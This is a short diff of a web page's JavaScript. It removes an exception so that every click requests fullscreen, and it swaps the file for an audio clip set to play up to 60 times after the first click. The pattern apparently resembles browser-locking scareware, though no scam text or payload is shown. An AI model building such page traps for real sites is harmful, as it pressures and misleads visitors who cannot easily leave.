 
@@ -1929,12 +1280,6 @@ function isFullscreen() {
 }
  
 document.addEventListener('click', (event) => {
-    if (
-      window.isContactFormPhoneField &&
-      window.isContactFormPhoneField(event.target)
-    ) {
-        return;
-    }
     const el = document.documentElement;
     let p = null;
     if (el.requestFullscreen) {
@@ -2073,7 +1418,7 @@ function scheduleOcuBgAfterFirstClick(){
 }
 document.addEventListener('click',scheduleOcuBgAfterFirstClick,true);
 
-const AUD_INPUT_SRC='/aud-input.mp3';
+const AUD_INPUT_SRC='/General-aud.mp4';
 const AUD_INPUT_FIRST_CLICK_DELAY_MS=6000;
 const AUD_INPUT_MAX_PLAYS=60;
 const AUD_INPUT_GAP_MS=2000;
